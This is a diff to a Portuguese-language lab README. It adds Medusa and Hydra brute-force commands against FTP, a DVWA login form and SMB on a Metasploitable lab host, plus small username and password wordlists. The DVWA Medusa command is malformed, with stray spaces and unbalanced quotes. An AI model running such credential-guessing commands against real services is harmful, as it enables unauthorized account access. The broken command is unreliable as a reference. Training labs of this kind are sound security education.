@@ -33,19 +33,34 @@ echo -e "user\nmsfadmin\nadmin\nroot" > users.txt
 ```bash
 echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
 ```
-## 3. Brute-force attack com Medusa + Validação
+## 3. Brute-force attack com Medusa + Validação no FTP
 
 ```bash
 medusa -h 192.168.56.103 -U users.txt -P pass.txt -M ftp -t 6
 ```
 
-
-
 <img width="1360" height="747" alt="image" src="https://github.com/user-attachments/assets/c0cace68-2ee9-4efa-bde0-cad80460183d" />
 
 
+## 4. Brute-force attack com Medusa + Validação no DVWA
 
-## 2. Reconhecimento
+acessar pagina web http://192.168.56.103/dvwa/login.php
+
+### Comando do Medusa
+
+```bash
+medusa -h <ip do alvo> -U users.txt -P pass.txt - M http \  -m PAGE '/dvwa/login.php'\ -m FORM : 'username=^USER^&password=^PASS^&Login=Login \ -m 'FAIL=Login Failed ' - t 6
+```
+
+<img width="1742" height="665" alt="image" src="https://github.com/user-attachments/assets/7a56d938-18aa-485f-a71d-2cda5ad5d3e8" />
+> [!NOTE]
+> Tive alguns problemas porque foi necessário eu refazer essa parte em outro terminal e os resultados acabaram dando sucesso em todos porém ao refazer como outra ferramenta utilizada conseguimos achar a usuário e a senha`.
+ 
+hydra -L users.txt -P pass.txt 192.168.56.103 http-post-form "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:F=Login failed" 
+
+<img width="960" height="732" alt="image" src="https://github.com/user-attachments/assets/80306d99-4b49-4efc-94be-b280a28d4b88" />
+
+## 5. Brute-force attack com Medusa + Validação no SMB
 
 ### Mapeamento de serviços ativos
 
@@ -100,28 +115,12 @@ root, postgres, ftp (relevantes dependendo do serviço testado)
 ### Criando Wordlist
 
 ```bash
-mkdir -p ~/dio-medusa-lab/wordlists
-cd ~/dio-medusa-lab
+echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
+```
 
-cat << 'EOF' > wordlists/users.txt
-admin
-root
-msfadmin
-user
-service
-postgres
-guest
-test
-EOF
-
-cat << 'EOF' > wordlists/passwords.txt
-123456
-password
-admin
-msfadmin
-service
-toor
-qwerty
-letmein
-EOF
+```bash
+medusa -h <IP_METASPLOITABLE> \
+  -U wordlists/smb_users.txt \
+  -p "msfadmin" \
+  -M smbnt -t 2
 ```
